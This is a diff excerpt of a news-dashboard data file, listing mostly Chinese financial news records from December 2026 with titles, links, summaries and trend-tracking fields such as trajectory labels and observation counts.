-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "下周别忘了打新！预期“高中签率”新股来了",
-     "url": "https://stock.eastmoney.com/news/11219,202612203959807139.html",
-     "time": "12-20 09:37",
-     "ts": 1797730639,
-     "summary": "【导读】下周2只新股可申购，宇隆科技发行股份总数排名年内第13位 A股打新投资者注意啦！ 根据目前发行安排，下周有2只新股可申购。 12月22日可申购深交所创业板新股宇隆科技，12月23日可申购北交所新股鑫巨宏。 宇隆科技此次发行的股份总数，排名2026年以来沪深两市新股第13位，即投资者申购宇隆科技，中签概率较高。 宇隆科技：国内显示用智能控制卡头部企业 宇隆科技的申购代码是301698，发行价与发行市盈率均尚未披露，参考行业市盈率为52.19倍。 宇隆科技此次发行股份总数",
+     "title": "明年国家将适当提高城乡居民基础养老金和退休人员基本养老金",
+     "url": "https://finance.eastmoney.com/news/1345,202612203959819215.html",
+     "time": "12-20 12:19",
+     "ts": 1797740380,
+     "summary": "第18届中国经济年会（2026—2027）今天在北京举办。中央财办分管日常工作的副主任、中央农办主任韩文秀在年会上表示，2027年，国家将适当提高城乡居民基础养老金和退休人员基本养老金，并向待遇较低的群体倾斜。 韩文秀表示，要强化普惠性、基础性、兜底性民生建设，加强政策衔接和资源统筹，提升困难群众救助帮扶质效，要织密扎牢社会保障网，适当提高城乡居民基础养老金和退休人员基本养老金，并向待遇较低的群体倾斜。要加强“一老一小”服务体系建设，落实老年护理服务能力提升行动，开展各类适老",
      "source": "东方财富资讯",
      "agenda_layer": "market",
      "language": "zh",
-     "id": "dd9eb7f5e57e",
+     "id": "85161741b8e8",
      "keywords_zh": [
       "财经 / 宏观"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:dd9eb7f5e57e",
+     "topic_id": "story:85161741b8e8",
      "cluster_size": 1,
      "sources": [
       "东方财富资讯"
@@ -23684,8 +23638,116 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "东方财富资讯",
-       "title": "下周别忘了打新！预期“高中签率”新股来了",
-       "url": "https://stock.eastmoney.com/news/11219,202612203959807139.html"
+       "title": "明年国家将适当提高城乡居民基础养老金和退休人员基本养老金",
+       "url": "https://finance.eastmoney.com/news/1345,202612203959819215.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       7
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "韩文秀：慎重出台有收缩效应的增量政策",
+     "url": "https://finance.eastmoney.com/news/1345,202612203959819026.html",
+     "time": "12-20 12:08",
+     "ts": 1797739702,
+     "summary": "中央财办分管日常工作的副主任、中央农办主任韩文秀20日在第18届中国经济年会（2026-2027）上表示，要强化宏观政策取向一致性评估的约束力，全面评估经济政策和非经济政策的影响，慎重出台有收缩效应的增量政策，及时评估和优化有明显收缩效应的存量政策。涉企重大政策调整要充分听取地方和企业的意见，留出合理过渡期，防止出现政策“打架”“急转弯”“翻烧饼”等情况。 相关报道 韩文秀：要扎实有序化解地方政府债务风险 第18届中国经济年会（2026—2027）今天在北京举办。中央财办分管",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "be46c58ccc70",
+     "keywords_zh": [
+      "政策变化"
+     ],
+     "event_type": "政策变化",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:be46c58ccc70",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "韩文秀：慎重出台有收缩效应的增量政策",
+       "url": "https://finance.eastmoney.com/news/1345,202612203959819026.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       8
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "“是时候抛弃Claude了！”Anthropic“对外封禁预训练，只供内部”引众怒",
+     "url": "https://wallstreetcn.com/articles/3788522",
+     "time": "12-20 11:27",
+     "ts": 1797737221,
+     "summary": "Anthropic宣布其下一代Claude Opus模型将拒绝协助外部用户的大型语言模型预训练研究，而公司内部研究模型不受任何限制。这一“对外封禁、对内豁免”的政策被批评者称为“拉上梯子”，在AI开发者、研究者和投资者群体中迅速引发大规模抵制。 抗议活动已在社交媒体上汇聚成#DeClaude标签，并迅速蔓延。AI研究先驱Yann LeCun（杨立昆）的一句“Time to declaude”成为导火索，e/acc创始人Guillaume Verdon（@BeffJezos）随",
+     "source": "华尔街见闻",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "6ed4632290c7",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:6ed4632290c7",
+     "cluster_size": 1,
+     "sources": [
+      "华尔街见闻"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "华尔街见闻",
+       "title": "“是时候抛弃Claude了！”Anthropic“对外封禁预训练，只供内部”引众怒",
+       "url": "https://wallstreetcn.com/articles/3788522"
       }
      ],
      "trajectory": {
@@ -23694,13 +23756,399 @@ window.DATA = {
        9
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
       "source_count": 1,
       "languages": [
        "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "长安汽车32亿出售阿维塔股权再按暂停键 知情人士：延期到2027年",
+     "url": "https://finance.eastmoney.com/news/1354,202612203959817672.html",
+     "time": "12-20 11:26",
+     "ts": 1797737202,
+     "summary": "在阿维塔冲击港股上市的关键时间，长安汽车计划转让阿维塔10%股权，如今再生变故。 18日，知情人向中新经纬透露，长安汽车或将主动暂缓阿维塔10%股权项目，原因可能是战略考量，也有可能是年底时间节点紧张，与战略投资人协商后拟延到2027年交易。 股权转让延期至2027年 这笔转让从今年11月12日启动。彼时，长安汽车通过上海联合产权交易所公开挂牌，拟转让所持阿维塔30651.4667万股股份，占阿维塔总股本的10%，挂牌底价为31.828亿元，原定披露日期截至12月10日。 按",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "bffb71fd9972",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:bffb71fd9972",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "长安汽车32亿出售阿维塔股权再按暂停键 知情人士：延期到2027年",
+       "url": "https://finance.eastmoney.com/news/1354,202612203959817672.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       10
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "韩文秀：关注就业结构性矛盾 加强对人工智能就业影响监测应对",
+     "url": "https://finance.eastmoney.com/news/1352,202612203959816458.html",
+     "time": "12-20 11:15",
+     "ts": 1797736542,
+     "summary": "第18届中国经济年会（2026—2027）今天在北京举办。中央财办分管日常工作的副主任、中央农办主任韩文秀在年会上表示，这次中央经济工作会议将财政、货币、就业三大政策并列，充分体现了党中央高度重视解决群众就业问题，我国将充分发挥中小微企业和服务业吸纳就业的重要作用，同时，加强对人工智能就业影响的监测评估和有效应对。韩文秀介绍，明年高校毕业生等劳动力供给刚性增长，而市场招聘需求不足，特别是高质量就业岗位不多，就业结构性矛盾突出，要构建就业友好型发展方式，扩大就业容量，优化就业结",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "ea6f6d9b11ad",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:ea6f6d9b11ad",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "韩文秀：关注就业结构性矛盾 加强对人工智能就业影响监测应对",
+       "url": "https://finance.eastmoney.com/news/1352,202612203959816458.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       11
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "超300亿元项目踩下刹车 锂电投资逻辑彻底变了",
+     "url": "https://stock.eastmoney.com/news/11134,202612203959816268.html",
+     "time": "12-20 11:13",
+     "ts": 1797736424,
+     "summary": "一笔笔动辄数十亿元的锂电投资，正踩下刹车，企业开始重新审视投资回报率。 道生天合12月16日宣布重新论证新能源及动力电池用胶粘剂等项目，并将项目达到预定可使用状态的日期延长一年。12月15日，璞泰来公告再次延期年产10万吨负极项目。今年以来，亿纬锂能调减项目投资，德方纳米和中科电气终止大规模产能建设，项目调整已经涉及多个材料环节。 一批项目停下，另一批项目仍在加速。据新京报贝壳财经记者不完全统计，今年截至目前锂电行业终止或延期的扩产项目涉及的原规划投资合计超过300亿元。部分",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "0708e2db89bf",
+     "keywords_zh": [
+      "扩产"
+     ],
+     "event_type": "扩产",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:0708e2db89bf",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "超300亿元项目踩下刹车 锂电投资逻辑彻底变了",
+       "url": "https://stock.eastmoney.com/news/11134,202612203959816268.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       12
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "下周重磅日程：美联储最爱通胀指标来袭、Anthropic入纳指，圣诞行情会如约而至吗？",
+     "url": "https://wallstreetcn.com/articles/3788523",
+     "time": "12-20 11:11",
+     "ts": 1797736305,
+     "summary": "12月21日 - 12月27日当周重磅财经事件一览，以下均为北京时间： 美联储12月议息落地后，市场在年末流动性中加速定价。日本央行12月18日加息至1.5%、创1995年以来最高，全球紧缩节奏再进一步。美股在期权到期与逼空行情中震荡，英伟达全周涨约12%、标普半导体指数涨10.92%；高盛衍生品团队称本轮逼空“像熊市反弹”。下周，随着圣诞周交易日缩短、流动性趋薄，通胀读数与政策变量将被放大，定价进入新一轮验证周。 见闻财经日历提醒下周重点关注： 首先，圣诞周流动性收紧，“美",
+     "source": "华尔街见闻",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "50672bc96740",
+     "keywords_zh": [
+      "英伟达",
+      "美联储"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:50672bc96740",
+     "cluster_size": 1,
+     "sources": [
+      "华尔街见闻"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "华尔街见闻",
+       "title": "下周重磅日程：美联储最爱通胀指标来袭、Anthropic入纳指，圣诞行情会如约而至吗？",
+       "url": "https://wallstreetcn.com/articles/3788523"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       13
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "iShares iBonds Oct 2028 Term TIPS ETF declares quarterly distribution of $0.4079",
+     "url": "https://seekingalpha.com/news/4684852-ishares-ibonds-oct-2028-term-tips-etf-declares-quarterly-distribution-of-04079",
+     "time": "12-20 11:07",
+     "ts": 1797736055,
+     "summary": "",
+     "source": "Seeking Alpha",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "7463aa4594d3",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:7463aa4594d3",
+     "cluster_size": 2,
+     "sources": [
+      "Seeking Alpha"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Seeking Alpha",
+       "title": "iShares iBonds Oct 2028 Term TIPS ETF declares quarterly distribution of $0.4079",
+       "url": "https://seekingalpha.com/news/4684852-ishares-ibonds-oct-2028-term-tips-etf-declares-quarterly-distribution-of-04079"
+      },
+      {
+       "source": "Seeking Alpha",
+       "title": "\"iShares iBonds Oct 2027 Term TIPS ETF declares quarterly distribution of $0.364054\t\"",
+       "url": "https://seekingalpha.com/news/4684851-ishares-ibonds-oct-2027-term-tips-etf-declares-quarterly-distribution-of-0364054"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       14
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "AI放大网络攻击威胁 金融行业警铃大作！加央行官员直呼囤现金",
+     "url": "https://bank.eastmoney.com/news/1174,202612203959815570.html",
+     "time": "12-20 11:01",
+     "ts": 1797735664,
+     "summary": "人工智能（AI）大幅增强了发动网络攻击的能力，一波黑客攻击正冲击全球经济中的各类企业，金融行业尤其面临风险。面对此情形，当局正敦促消费者做好准备。 金融机构的危机 从近几周的网络安全情况来看，没有金融机构是安全的，从全球巨头到社区贷款机构皆然。 阿波罗旗下保险部门Athene本周披露，其数天前遭遇网络攻击。虽然没有证据表明客户资金损失，但该公司作为预防措施将部分系统下线。 Athene首席执行官Grant Kvalheim在声明中表示，“人工智能代理正在改变每家金融机构的网络",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "05986d96d0ac",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:05986d96d0ac",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "AI放大网络攻击威胁 金融行业警铃大作！加央行官员直呼囤现金",
+       "url": "https://bank.eastmoney.com/news/1174,202612203959815570.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       15
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Key deals this week: Endeavour Silver, CGI, AstraZeneca, GSK, and more",
+     "url": "https://seekingalpha.com/news/4684850-key-deals-this-week-endeavour-silver-cgi-astrazeneca-gsk-and-more",
+     "time": "12-20 10:45",
+     "ts": 1797734732,
+     "summary": "",
+     "source": "Seeking Alpha",
+     "agenda_layer": "market",
+     "language": "en",
+     "id": "af6b553d9778",
+     "keywords_zh": [
+      "白银"
+     ],
+     "event_type": "",
+     "related_assets": [
+      "国投白银LOF"
+     ],
+     "relevance_score": 5,
+     "topic_id": "story:af6b553d9778",
+     "cluster_size": 1,
+     "sources": [
+      "Seeking Alpha"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Seeking Alpha",
+       "title": "Key deals this week: Endeavour Silver, CGI, AstraZeneca, GSK, and more",
+       "url": "https://seekingalpha.com/news/4684850-key-deals-this-week-endeavour-silver-cgi-astrazeneca-gsk-and-more"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       16
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
       ],
       "agenda_layers": [
        "market"
@@ -23743,11 +24191,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       10
+       10,
+       17
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -23755,115 +24204,6 @@ window.DATA = {
       "source_count": 1,
       "languages": [
        "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "王兴兴演讲提及马斯克与SpaceX：算力是未来竞争关键",
-     "url": "https://stock.eastmoney.com/news/11134,202612203959804270.html",
-     "time": "12-20 09:06",
-     "ts": 1797728776,
-     "summary": "近日，在北京举办的一场企业论坛上，宇树科技创始人兼CEO王兴兴在介绍宇树科技的机器人成果后指出：“大家可以关注SpaceX这家公司。它原本是一家火箭公司，但现在已经快要成为全球最大的算力公司了。” 王兴兴进一步表示，SpaceX在美国大规模建设算力设施，马斯克本人也在推进相关算力工厂。这不是王兴兴第一次提及马斯克主导的算力布局。 算力成为关键 “马斯克希望建造非常大规模的算力工厂，也希望未来的AI芯片由他自己来制造。”王兴兴在演讲中说道。 他认为马斯克的选择方向清晰：“某种意",
-     "source": "东方财富资讯",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "1838d3b75b0c",
-     "keywords_zh": [
-      "人工智能",
-      "机器人"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:1838d3b75b0c",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富资讯"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富资讯",
-       "title": "王兴兴演讲提及马斯克与SpaceX：算力是未来竞争关键",
-       "url": "https://stock.eastmoney.com/news/11134,202612203959804270.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       11
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "年内94家企业终止IPO：北交所占比近六成 有企业主动撤回后仍被监管追责",
-     "url": "https://finance.eastmoney.com/news/11158,202612203959802117.html",
-     "time": "12-20 08:22",
-     "ts": 1797726139,
-     "summary": "12月17日，中国盐业股份有限公司(下称中盐股份)撤回沪市主板IPO申请，从受理到撤回历时352天。这是年内又一家停在“入口关”前的企业。 中新经纬根据交易所IPO终止审核信息统计，截至12月17日，年内沪深北交易所共有94家拟IPO(首次公开募股)企业终止审核(撤材料+终止注册)。业内人士认为，企业主动撤回上市申请，是基本面、监管压力与估值环境三重因素共振的结果。 北交所成撤单“高发区” 分板块看，终止IPO的企业高度集中于北交所，94家终止企业中，北交所53家，科创板19",
-     "source": "东方财富资讯",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "2ca204821965",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:2ca204821965",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富资讯"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富资讯",
-       "title": "年内94家企业终止IPO：北交所占比近六成 有企业主动撤回后仍被监管追责",
-       "url": "https://finance.eastmoney.com/news/11158,202612203959802117.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       12
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
       ],
       "agenda_layers": [
        "market"
@@ -23906,18 +24246,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "decay",
       "points": [
-       30,
        35,
        45,
        37,
        37,
        42,
        41,
-       13
+       13,
+       18
       ],
-      "observations": 8,
+      "observations": 9,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -23967,11 +24307,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       14
+       14,
+       19
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -24021,11 +24362,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       15
+       15,
+       20
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -24075,11 +24417,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       16
+       16,
+       21
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -24129,7 +24472,7 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
        39,
        44,
@@ -24137,9 +24480,10 @@ window.DATA = {
        37,
        35,
        36,
-       17
+       17,
+       22
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -24189,11 +24533,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       18
+       18,
+       23
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -24243,16 +24588,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
        18,
        22,
        38,
        36,
        37,
-       19
+       19,
+       24
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -24302,18 +24648,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       21,
        38,
        37,
        16,
        35,
        34,
        35,
-       20
+       20,
+       25
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -24363,12 +24709,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "decay",
       "points": [
        20,
-       21
+       21,
+       26
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -24381,168 +24728,6 @@ window.DATA = {
        "market"
       ],
       "time_windows": 2
-     }
-    },
-    {
-     "title": "Real estate stocks rise alongside broader markets; 2027 may hold positive surprises",
-     "url": "https://seekingalpha.com/news/4684761-real-estate-stocks-rise-alongside-broader-markets-2027-may-hold-positive-surprises",
-     "time": "12-20 01:00",
-     "ts": 1797699632,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "a3bf80645d0e",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:a3bf80645d0e",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "Real estate stocks rise alongside broader markets; 2027 may hold positive surprises",
-       "url": "https://seekingalpha.com/news/4684761-real-estate-stocks-rise-alongside-broader-markets-2027-may-hold-positive-surprises"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       22
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Hims & Hers adds Novo's Glemway as new weight loss option",
-     "url": "https://seekingalpha.com/news/4684847-hims-and-hers-adds-novo-glemway-new-weight-loss-option",
-     "time": "12-20 00:07",
-     "ts": 1797696474,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "3f443af64ece",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:3f443af64ece",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "Hims & Hers adds Novo's Glemway as new weight loss option",
-       "url": "https://seekingalpha.com/news/4684847-hims-and-hers-adds-novo-glemway-new-weight-loss-option"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       23
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Insider trades: Walt Disney, Adobe, Costco among notable names",
-     "url": "https://seekingalpha.com/news/4684659-insider-trades-walt-disney-adobe-costco-among-notable-names",
-     "time": "12-20 00:03",
-     "ts": 1797696188,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "393efd91ecfa",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:393efd91ecfa",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "Insider trades: Walt Disney, Adobe, Costco among notable names",
-       "url": "https://seekingalpha.com/news/4684659-insider-trades-walt-disney-adobe-costco-among-notable-names"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       24
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
      }
     },
     {
@@ -24580,11 +24765,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       25
+       25,
+       27
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -24634,11 +24820,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       26
+       26,
+       28
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -24688,11 +24875,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       27
+       27,
+       29
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -24742,12 +24930,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        6,
-       28
+       28,
+       30
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -24797,12 +24986,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        14,
-       29
+       29,
+       31
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -24818,100 +25008,44 @@ window.DATA = {
      }
     },
     {
-     "title": "谁能决定美国AI基建的成败？高盛点名数据中心建设关键州",
-     "url": "https://wallstreetcn.com/articles/3788496",
-     "time": "12-19 19:48",
-     "ts": 1797680915,
